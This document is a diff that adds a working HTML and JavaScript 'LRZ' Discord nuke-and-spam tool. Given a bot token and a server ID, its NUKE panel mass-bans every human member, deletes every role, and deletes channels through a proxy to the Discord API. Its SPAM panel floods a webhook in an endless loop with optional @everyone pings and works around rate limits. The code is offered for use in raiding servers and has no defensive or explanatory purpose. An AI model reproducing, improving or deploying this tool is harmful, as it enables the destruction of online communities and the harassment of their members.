@@ -1,0 +1,449 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<meta name="theme-color" content="#000000">
+<title>LRZ</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@900&family=Russo+One&family=Inter:wght@400;700;900&display=swap" rel="stylesheet">
+<style>
+  *{margin:0;padding:0;box-sizing:border-box}
+  html,body{width:100%;height:100%;overflow:hidden;background:#000;-webkit-tap-highlight-color:transparent;font-family:"Inter",system-ui,sans-serif}
+  #stage{position:fixed;inset:0;width:100vw;height:100vh;background:#000;display:block}
+  #stage video{position:absolute;inset:0;width:100%;height:100%;object-fit:cover;object-position:center center;background:#000;display:block}
+  #uiScale{position:fixed;inset:0;z-index:20;pointer-events:none;transform:scale(0.5);transform-origin:top center}
+  #lrz{position:absolute;top:2vh;left:50%;transform:translateX(-50%);text-align:center;width:100%;padding:0 10px;perspective:900px}
+  #lrz .txt{display:inline-block;font-family:"Orbitron","Russo One",sans-serif;font-weight:900;font-size:clamp(56px,13vw,190px);letter-spacing:clamp(6px,1.6vw,22px);line-height:1;color:#fff;text-transform:uppercase;transform-style:preserve-3d;transform:rotateX(14deg) rotateZ(-2deg);text-shadow:0 1px 0 #d8d8e8,0 2px 0 #c0c0d4,0 3px 0 #a8a8c0,0 4px 0 #9090ac,0 5px 0 #787898,0 6px 0 #606084,0 7px 0 #484870,0 8px 0 #30305c,0 9px 0 #181848,0 0 18px rgba(124,92,255,.85),0 0 42px rgba(255,59,107,.65),0 0 80px rgba(124,92,255,.45),0 22px 40px rgba(0,0,0,.85);background:linear-gradient(180deg,#fff 0%,#e8e8ff 40%,#b9a8ff 70%,#7c5cff 100%);-webkit-background-clip:text;background-clip:text;-webkit-text-fill-color:transparent;animation:floaty 4.5s ease-in-out infinite,glowPulse 3.2s ease-in-out infinite}
+  @keyframes floaty{0%,100%{transform:rotateX(14deg) rotateZ(-2deg) translateY(0)}50%{transform:rotateX(14deg) rotateZ(-2deg) translateY(-10px)}}
+  @keyframes glowPulse{0%,100%{filter:drop-shadow(0 0 14px rgba(124,92,255,.55)) drop-shadow(0 0 30px rgba(255,59,107,.35))}50%{filter:drop-shadow(0 0 26px rgba(124,92,255,.95)) drop-shadow(0 0 55px rgba(255,59,107,.7))}}
+  #dock{position:absolute;top:clamp(120px,20vh,210px);left:50%;transform:translateX(-50%);width:min(600px,90vw);padding:10px;border-radius:16px;background:linear-gradient(160deg,rgba(255,255,255,.10),rgba(255,255,255,.035));border:1px solid rgba(255,255,255,.16);backdrop-filter:blur(22px) saturate(160%);-webkit-backdrop-filter:blur(22px) saturate(160%);box-shadow:0 20px 60px rgba(0,0,0,.55),inset 0 1px 0 rgba(255,255,255,.18),0 0 40px rgba(124,92,255,.22);pointer-events:auto}
+  .tabrow{display:flex;gap:6px;align-items:stretch}
+  .tab{flex:1 1 0;text-align:center;padding:9px 6px;border-radius:11px;font-weight:900;font-size:clamp(.78rem,2vw,.95rem);letter-spacing:1.1px;color:#c9c9e6;background:rgba(255,255,255,.05);border:1px solid rgba(255,255,255,.10);cursor:pointer;user-select:none;position:relative;overflow:hidden;transition:.25s cubic-bezier(.2,.8,.2,1)}
+  .tab:hover{color:#fff;background:rgba(255,255,255,.10);transform:translateY(-1px)}
+  .tab.active{color:#0a0a0f;background:linear-gradient(135deg,#ff3b6b,#7c5cff);border-color:transparent;box-shadow:0 8px 26px rgba(124,92,255,.55),inset 0 1px 0 rgba(255,255,255,.45);transform:translateY(-1px)}
+  .tab.active::after{content:"";position:absolute;inset:0;background:linear-gradient(120deg,transparent 20%,rgba(255,255,255,.5) 50%,transparent 80%);transform:translateX(-120%);animation:sheen 2.6s infinite}
+  @keyframes sheen{0%{transform:translateX(-120%)}60%,100%{transform:translateX(120%)}}
+  .row2{display:flex;gap:6px;margin-top:6px}
+  .btn2{flex:1 1 0;display:flex;align-items:center;justify-content:center;gap:7px;padding:8px 6px;border-radius:11px;font-weight:800;font-size:clamp(.74rem,1.8vw,.9rem);cursor:pointer;user-select:none;border:1px solid rgba(255,255,255,.14);background:rgba(255,255,255,.055);color:#e8e8ff;transition:.22s;position:relative}
+  .btn2:hover{background:rgba(255,255,255,.12);transform:translateY(-1px)}
+  .btn2:active{transform:translateY(0)}
+  .btn2.copy{border-color:rgba(51,224,161,.35);color:#b9ffe6}
+  .btn2.copy:hover{box-shadow:0 0 22px rgba(51,224,161,.35)}
+  .btn2.copy.copied{background:rgba(51,224,161,.22);color:#fff;box-shadow:0 0 26px rgba(51,224,161,.6)}
+  .btn2.vip{border-color:rgba(255,176,32,.4);color:#ffe0a3;background:linear-gradient(135deg,rgba(255,176,32,.18),rgba(124,92,255,.14))}
+  .btn2.vip:hover{box-shadow:0 0 26px rgba(255,176,32,.5)}
+  .btn2.vip .lock{display:inline-grid;place-items:center;width:20px;height:20px;flex:none}
+  .btn2.vip svg{width:100%;height:100%}
+  .panel-inner{margin-top:6px;padding:10px;border-radius:12px;background:rgba(0,0,0,.35);border:1px solid rgba(255,255,255,.10);display:none;flex-direction:column;gap:7px}
+  .panel-inner.show{display:flex}
+  .sp-field label{display:block;font-size:.72rem;color:#9a9ab0;font-weight:700;margin-bottom:3px;letter-spacing:.4px}
+  .sp-field input[type=text],.sp-field input[type=url],.sp-field input[type=password],.sp-field textarea,.sp-field input[type=number]{width:100%;background:rgba(0,0,0,.45);color:#eaeaf2;border:1px solid rgba(255,255,255,.14);border-radius:9px;padding:7px 10px;font-size:.82rem;font-family:inherit;outline:none;transition:.2s}
+  .sp-field input:focus,.sp-field textarea:focus{border-color:#7c5cff;box-shadow:0 0 0 2px rgba(124,92,255,.3)}
+  .sp-field textarea{resize:vertical;min-height:52px;line-height:1.5}
+  .sp-row{display:flex;gap:7px;align-items:flex-end}
+  .sp-row .sp-field{flex:1 1 0}
+  .toggle-wrap{display:flex;align-items:center;gap:8px;padding:7px 10px;background:rgba(255,255,255,.04);border:1px solid rgba(255,255,255,.10);border-radius:9px;cursor:pointer;user-select:none;font-size:.8rem;font-weight:700;color:#c9c9e6}
+  .toggle-wrap .track{position:relative;width:36px;height:20px;border-radius:999px;background:rgba(255,255,255,.12);transition:.22s;flex:none}
+  .toggle-wrap .track::after{content:"";position:absolute;top:2px;left:2px;width:16px;height:16px;border-radius:50%;background:#fff;transition:.22s;box-shadow:0 2px 6px rgba(0,0,0,.4)}
+  .toggle-wrap.on .track{background:linear-gradient(135deg,#ff3b6b,#7c5cff)}
+  .toggle-wrap.on .track::after{transform:translateX(16px)}
+  .toggle-wrap.on{color:#fff;border-color:rgba(124,92,255,.45)}
+  .sp-actions{display:flex;gap:7px;margin-top:2px}
+  .sp-btn{flex:1 1 0;padding:8px 8px;border-radius:10px;font-weight:900;font-size:.85rem;cursor:pointer;border:none;color:#0a0a0f;background:linear-gradient(135deg,#33e0a1,#1fb27f);box-shadow:0 6px 18px rgba(51,224,161,.4),inset 0 1px 0 rgba(255,255,255,.5);transition:.2s}
+  .sp-btn:hover{transform:translateY(-1px)}
+  .sp-btn:active{transform:translateY(0)}
+  .sp-btn.stop{background:linear-gradient(135deg,#ff3b6b,#c82850);color:#fff;box-shadow:0 6px 18px rgba(255,59,107,.45),inset 0 1px 0 rgba(255,255,255,.3)}
+  .sp-btn.confirm{background:linear-gradient(135deg,#ffb020,#ff7a00);color:#0a0a0f;box-shadow:0 6px 18px rgba(255,176,32,.5),inset 0 1px 0 rgba(255,255,255,.5)}
+  .sp-btn:disabled{opacity:.4;cursor:not-allowed;transform:none}
+  .sp-status{font-size:.72rem;color:#9a9ab0;text-align:center;margin-top:2px;min-height:16px}
+  .sp-status.ok{color:#33e0a1}
+  .sp-status.err{color:#ff3b6b}
+  .extra{display:none;flex-direction:column;gap:7px}
+  .extra.show{display:flex}
+  #unlock{position:fixed;inset:0;z-index:30;background:transparent;cursor:pointer}
+  #unlock.hidden{display:none}
+</style>
+</head>
+<body>
+
+  <div id="stage">
+    <video id="v" autoplay loop playsinline webkit-playsinline preload="auto"
+           disablepictureinpicture
+           controlslist="nodownload nofullscreen noremoteplayback">
+      <source src="https://www.image2url.com/r2/default/videos/1797293530244-d267e090-10f7-43a7-8854-719d444841b3.mp4" type="video/mp4">
+    </video>
+  </div>
+
+  <div id="uiScale">
+    <div id="lrz"><span class="txt">LRZ</span></div>
+
+    <div id="dock">
+      <div class="tabrow">
+        <div class="tab active" data-tab="nuke">NUKE</div>
+        <div class="tab" data-tab="spam">SPAM</div>
+      </div>
+
+      <div id="nukePanel" class="panel-inner show">
+        <div class="sp-row">
+          <div class="sp-field" style="flex:2 1 0">
+            <label>Discord Token</label>
+            <input id="nkToken" type="password" placeholder="Bot token..." dir="ltr">
+          </div>
+          <div class="sp-field" style="flex:1 1 0">
+            <label>Server ID</label>
+            <input id="nkGuildId" type="text" placeholder="123456789012345678" dir="ltr">
+          </div>
+        </div>
+
+        <div class="toggle-wrap" id="nkBanToggle">
+          <span class="track"></span>
+          <span class="lbl">BAN ALL — OFF</span>
+        </div>
+
+        <div class="toggle-wrap" id="nkRolesToggle">
+          <span class="track"></span>
+          <span class="lbl">Delete Roles — OFF</span>
+        </div>
+
+        <div class="toggle-wrap" id="nkRoomsToggle">
+          <span class="track"></span>
+          <span class="lbl">Delete Rooms — OFF</span>
+        </div>
+
+        <div class="extra" id="nkRoomsExtra">
+          <div class="sp-row">
+            <div class="sp-field" style="flex:2 1 0">
+              <label>Room names (comma separated)</label>
+              <input id="nkRoomNames" type="text" placeholder="general, memes, chat">
+            </div>
+            <div class="sp-field" style="flex:0 0 90px">
+              <label>Count</label>
+              <input id="nkRoomCount" type="number" value="3" min="1">
+            </div>
+          </div>
+        </div>
+
+        <div class="sp-actions">
+          <button class="sp-btn confirm" id="nkConfirm">CONFIRM</button>
+        </div>
+
+        <div class="sp-status" id="nkStatus">Ready</div>
+      </div>
+
+      <div id="spamPanel" class="panel-inner">
+        <div class="sp-field">
+          <label>Webhook URL</label>
+          <input id="spWebhook" type="url" placeholder="https://discord.com/api/webhooks/..." dir="ltr">
+        </div>
+        <div class="sp-field">
+          <label>Message</label>
+          <textarea id="spMessage" placeholder="Type your message..." dir="ltr">LRZ</textarea>
+        </div>
+        <div class="sp-row">
+          <div class="sp-field">
+            <label>Delay (ms)</label>
+            <input id="spDelay" type="number" value="100" min="0" step="10">
+          </div>
+          <div class="sp-field">
+            <label>Ping</label>
+            <div class="toggle-wrap" id="pingToggle">
+              <span class="track"></span>
+              <span class="lbl">OFF</span>
+            </div>
+          </div>
+        </div>
+        <div class="sp-actions">
+          <button class="sp-btn" id="spStart">START</button>
+          <button class="sp-btn stop" id="spStop" disabled>STOP</button>
+        </div>
+        <div class="sp-status" id="spStatus">Ready</div>
+      </div>
+
+      <div class="row2">
+        <div class="btn2 copy" id="copyServer"><span>Copy Server</span></div>
+        <div class="btn2 vip" id="vipBtn">
+          <span class="lock">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+              <rect x="4" y="10" width="16" height="11" rx="2.5"/>
+              <path d="M8 10V7a4 4 0 0 1 8 0v3"/>
+              <circle cx="12" cy="15.5" r="1.4" fill="currentColor" stroke="none"/>
+            </svg>
+          </span>
+          <span>VIP</span>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div id="unlock"></div>
+
+<script>
+(function(){
+  "use strict";
+
+  const v = document.getElementById("v");
+  const unlock = document.getElementById("unlock");
+  function hideUnlock(){ unlock.classList.add("hidden"); }
+  function playMuted(){ v.muted = true; const p = v.play(); if(p && p.catch) p.catch(()=>{}); }
+  function waitForGesture(){
+    const onGesture = ()=>{ v.muted = false; v.play().catch(()=>{}); hideUnlock(); removeAll(); };
+    function removeAll(){
+      window.removeEventListener("pointerdown", onGesture);
+      window.removeEventListener("touchstart", onGesture);
+      window.removeEventListener("keydown", onGesture);
+      unlock.removeEventListener("click", onGesture);
+    }
+    window.addEventListener("pointerdown", onGesture);
+    window.addEventListener("touchstart", onGesture);
+    window.addEventListener("keydown", onGesture);
+    unlock.addEventListener("click", onGesture);
+  }
+  function boot(){
+    v.muted = false;
+    const p = v.play();
+    if(p && p.catch){ p.catch(()=>{ playMuted(); waitForGesture(); }); }
+    else { hideUnlock(); }
+  }
+  v.addEventListener("ended", ()=>{ v.currentTime = 0; v.play().catch(()=>{}); });
+  if(v.readyState >= 2) boot();
+  else v.addEventListener("canplay", boot, { once:true });
+  document.addEventListener("visibilitychange", ()=>{ if(!document.hidden && v.paused){ v.play().catch(()=>{}); } });
+
+  const tabs = document.querySelectorAll(".tab");
+  const nukePanel = document.getElementById("nukePanel");
+  const spamPanel = document.getElementById("spamPanel");
+  tabs.forEach(tab=>{
+    tab.addEventListener("click", ()=>{
+      tabs.forEach(t=>t.classList.remove("active"));
+      tab.classList.add("active");
+      if(tab.dataset.tab === "spam"){ spamPanel.classList.add("show"); nukePanel.classList.remove("show"); }
+      else { nukePanel.classList.add("show"); spamPanel.classList.remove("show"); }
+    });
+  });
+
+  const copyBtn = document.getElementById("copyServer");
+  const SERVER_LINK = "https://discord.gg/your-server-here";
+  function copyText(text){
+    if(navigator.clipboard && navigator.clipboard.writeText){ return navigator.clipboard.writeText(text); }
+    return new Promise((resolve, reject)=>{
+      try{
+        const ta = document.createElement("textarea");
+        ta.value = text; ta.style.position = "fixed"; ta.style.opacity = "0";
+        document.body.appendChild(ta); ta.select();
+        document.execCommand("copy"); document.body.removeChild(ta); resolve();
+      }catch(e){ reject(e); }
+    });
+  }
+  copyBtn.addEventListener("click", ()=>{
+    copyText(SERVER_LINK).then(()=>{
+      copyBtn.classList.add("copied");
+      const span = copyBtn.querySelector("span:last-child");
+      const old = span.textContent;
+      span.textContent = "Copied";
+      setTimeout(()=>{ copyBtn.classList.remove("copied"); span.textContent = old; }, 1600);
+    }).catch(()=>{});
+  });
+
+  const vipBtn = document.getElementById("vipBtn");
+  vipBtn.addEventListener("click", ()=>{
+    vipBtn.animate([{transform:"scale(1)"},{transform:"scale(.96)"},{transform:"scale(1)"}],{duration:180,easing:"ease-out"});
+  });
+
+  const pingToggle = document.getElementById("pingToggle");
+  let pingOn = false;
+  pingToggle.addEventListener("click", ()=>{
+    pingOn = !pingOn;
+    pingToggle.classList.toggle("on", pingOn);
+    pingToggle.querySelector(".lbl").textContent = pingOn ? "ON" : "OFF";
+  });
+
+  const spWebhook = document.getElementById("spWebhook");
+  const spMessage = document.getElementById("spMessage");
+  const spDelay   = document.getElementById("spDelay");
+  const spStart   = document.getElementById("spStart");
+  const spStop    = document.getElementById("spStop");
+  const spStatus  = document.getElementById("spStatus");
+  let running = false, abort = false;
+  function setSpStatus(msg, cls){ spStatus.textContent = msg; spStatus.className = "sp-status" + (cls ? " " + cls : ""); }
+  function sleep(ms){ return new Promise(r=>setTimeout(r, ms)); }
+  async function sendOnce(url, content){
+    const res = await fetch(url, { method:"POST", headers:{"Content-Type":"application/json"}, body:JSON.stringify({content}) });
+    return res;
+  }
+  async function spamLoop(){
+    const url = spWebhook.value.trim();
+    if(!url || !/^https?:\/\//i.test(url)){ setSpStatus("Invalid webhook URL","err"); return; }
+    const baseMsg = spMessage.value || "";
+    const delayMs = Math.max(0, +spDelay.value || 0);
+    const content = pingOn ? ("@everyone @here " + baseMsg) : baseMsg;
+    running = true; abort = false;
+    spStart.disabled = true; spStop.disabled = false;
+    setSpStatus("Running...","ok");
+    let sent = 0, fail = 0;
+    while(!abort){
+      try{
+        const res = await sendOnce(url, content);
+        if(res.ok){ sent++; setSpStatus(`Running — OK ${sent} / FAIL ${fail}`,"ok"); }
+        else if(res.status === 429){
+          const ra = res.headers.get("Retry-After");
+          const wait = ra ? +ra * 1000 : 2000;
+          fail++; setSpStatus(`429 — wait ${wait}ms — OK ${sent} / FAIL ${fail}`,"err");
+          await sleep(wait); continue;
+        } else { fail++; setSpStatus(`Error ${res.status} — OK ${sent} / FAIL ${fail}`,"err"); }
+      }catch(err){ fail++; setSpStatus(`Network error — OK ${sent} / FAIL ${fail}`,"err"); }
+      if(abort) break;
+      await sleep(delayMs);
+    }
+    running = false; spStart.disabled = false; spStop.disabled = true;
+    setSpStatus(`Stopped — OK ${sent} / FAIL ${fail}`,"ok");
+  }
+  spStart.addEventListener("click", ()=>{ if(!running) spamLoop(); });
+  spStop.addEventListener("click", ()=>{ abort = true; });
+
+  const nkBanToggle = document.getElementById("nkBanToggle");
+  const nkRolesToggle = document.getElementById("nkRolesToggle");
+  const nkRoomsToggle = document.getElementById("nkRoomsToggle");
+  const nkRoomsExtra = document.getElementById("nkRoomsExtra");
+  let banOn = false, rolesOn = false, roomsOn = false;
+  nkBanToggle.addEventListener("click", ()=>{
+    banOn = !banOn; nkBanToggle.classList.toggle("on", banOn);
+    nkBanToggle.querySelector(".lbl").textContent = "BAN ALL — " + (banOn ? "ON" : "OFF");
+  });
+  nkRolesToggle.addEventListener("click", ()=>{
+    rolesOn = !rolesOn; nkRolesToggle.classList.toggle("on", rolesOn);
+    nkRolesToggle.querySelector(".lbl").textContent = "Delete Roles — " + (rolesOn ? "ON" : "OFF");
+  });
+  nkRoomsToggle.addEventListener("click", ()=>{
+    roomsOn = !roomsOn; nkRoomsToggle.classList.toggle("on", roomsOn);
+    nkRoomsToggle.querySelector(".lbl").textContent = "Delete Rooms — " + (roomsOn ? "ON" : "OFF");
+    nkRoomsExtra.classList.toggle("show", roomsOn);
+  });
+
+  /* ===== PROXY API ===== */
+  const API = "/proxy";  // Vercel rewrite -> /api/proxy
+  async function api(path, token, options){
+    // Kirim path Discord sebagai query param
+    const url = API + "?path=" + encodeURIComponent(path);
+    const res = await fetch(url, Object.assign({
+      headers: {
+        "X-Discord-Token": token,
+        "Content-Type": "application/json"
+      }
+    }, options || {}));
+    return res;
+  }
+
+  const nkToken   = document.getElementById("nkToken");
+  const nkGuildId = document.getElementById("nkGuildId");
+  const nkRoomNames = document.getElementById("nkRoomNames");
+  const nkRoomCount = document.getElementById("nkRoomCount");
+  const nkConfirm = document.getElementById("nkConfirm");
+  const nkStatus  = document.getElementById("nkStatus");
+  function setNkStatus(msg, cls){ nkStatus.textContent = msg; nkStatus.className = "sp-status" + (cls ? " " + cls : ""); }
+
+  async function nuke(){
+    const token = nkToken.value.trim();
+    const guildId = nkGuildId.value.trim();
+    if(!token){ setNkStatus("Token missing","err"); return; }
+    if(!guildId || !/^\d{15,25}$/.test(guildId)){ setNkStatus("Invalid Server ID","err"); return; }
+    if(!banOn && !rolesOn && !roomsOn){ setNkStatus("Select at least one action","err"); return; }
+
+    nkConfirm.disabled = true;
+    setNkStatus("Verifying bot...","ok");
+
+    let meRes;
+    try{ meRes = await api("/users/@me", token, { method:"GET" }); }
+    catch(err){ setNkStatus("Connection failed","err"); nkConfirm.disabled = false; return; }
+    if(!meRes.ok){ setNkStatus("Invalid token","err"); nkConfirm.disabled = false; return; }
+    const me = await meRes.json();
+    setNkStatus(`Bot: ${me.username}`,"ok");
+
+    let gRes;
+    try{ gRes = await api(`/guilds/${guildId}`, token, { method:"GET" }); }
+    catch(err){ setNkStatus("Guild fetch failed","err"); nkConfirm.disabled = false; return; }
+    if(!gRes.ok){ setNkStatus("Bot not in server or wrong ID","err"); nkConfirm.disabled = false; return; }
+    const guild = await gRes.json();
+    setNkStatus(`Guild: ${guild.name} — starting...`,"ok");
+
+    let totalBans = 0, totalRoleDeletes = 0, totalRoomDeletes = 0;
+
+    if(banOn){
+      try{
+        let after = "0";
+        for(let page = 0; page < 100; page++){
+          const memRes = await api(`/guilds/${guildId}/members?limit=1000&after=${after}`, token, { method:"GET" });
+          if(!memRes.ok) break;
+          const members = await memRes.json();
+          if(!Array.isArray(members) || members.length === 0) break;
+          for(const m of members){
+            if(m.user && m.user.id === me.id) continue;
+            if(m.user && m.user.bot) continue;
+            try{
+              const bRes = await api(`/guilds/${guildId}/bans/${m.user.id}`, token, {
+                method:"PUT", body: JSON.stringify({ delete_message_seconds: 0 })
+              });
+              if(bRes.ok) totalBans++;
+            }catch(_){}
+            setNkStatus(`Banning... ${totalBans}`,"ok");
+            await sleep(30);
+          }
+          after = members[members.length - 1].user.id;
+          if(members.length < 1000) break;
+        }
+      }catch(_){}
+    }
+
+    if(rolesOn){
+      try{
+        const rolesRes = await api(`/guilds/${guildId}/roles`, token, { method:"GET" });
+        if(rolesRes.ok){
+          const roles = await rolesRes.json();
+          for(const r of roles){
+            if(r.name === "@everyone") continue;
+            if(r.managed) continue;
+            try{
+              const dRes = await api(`/guilds/${guildId}/roles/${r.id}`, token, { method:"DELETE" });
+              if(dRes.ok) totalRoleDeletes++;
+            }catch(_){}
+            setNkStatus(`Deleting roles... ${totalRoleDeletes}`,"ok");
+            await sleep(30);
+          }
+        }
+      }catch(_){}
+    }
+
+    if(roomsOn){
+      try{
+        const chRes = await api(`/guilds/${guildId}/channels`, token, { method:"GET" });
+        if(chRes.ok){
+          const channels = await chRes.json();
+          const namesWanted = (nkRoomNames.value || "").split(",").map(s=>s.trim().toLowerCase()).filter(Boolean);
+          const maxCount = Math.max(1, +nkRoomCount.value || 1);
+          let deleted = 0;
+          for(const ch of channels){
+            if(deleted >= maxCount) break;
+            if(ch.type !== 0 && ch.type !== 2) continue;
+            if(namesWanted.length > 0 && !namesWanted.includes((ch.name||"").toLowerCase())) continue;
+            try{
+              const dRes = await api(`/channels/${ch.id}`, token, { method:"DELETE" });
+              if(dRes.ok){ totalRoomDeletes++; deleted++; }
+            }catch(_){}
+            setNkStatus(`Deleting rooms... ${totalRoomDeletes}`,"ok");
+            await sleep(30);
+          }
+        }
+      }catch(_){}
+    }
+
+    setNkStatus(`Done — BAN ${totalBans} / ROLES ${totalRoleDeletes} / ROOMS ${totalRoomDeletes}`,"ok");
+    nkConfirm.disabled = false;
+  }
+
+  nkConfirm.addEventListener("click", ()=>{ nuke(); });
+
+})();
+</script>
+</body>
+</html>
